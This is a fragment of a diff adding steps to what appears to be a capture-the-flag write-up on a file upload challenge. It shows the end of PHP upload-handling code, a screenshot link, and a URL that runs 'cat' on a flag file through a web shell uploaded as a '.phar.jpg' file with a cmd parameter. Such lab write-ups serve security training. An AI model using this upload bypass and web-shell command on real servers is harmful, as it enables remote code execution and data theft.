@@ -113,3 +113,11 @@ if (move_uploaded_file($_FILES["uploadFile"]["tmp_name"], $target_file)) {
 }
 
 ```
+
+Next, use: 
+
+<img width="686" height="325" alt="image" src="https://github.com/user-attachments/assets/fbf8f7f7-babc-4581-9d73-ec6e96218ca4" />
+
+Then:
+
+http://154.57.164.73:35978/contact/user_feedback_submissions/261214_images.phar.jpg?cmd=cat+/flag_2b8f1d2da162d8c44b3696a1dd8a91c9.txt
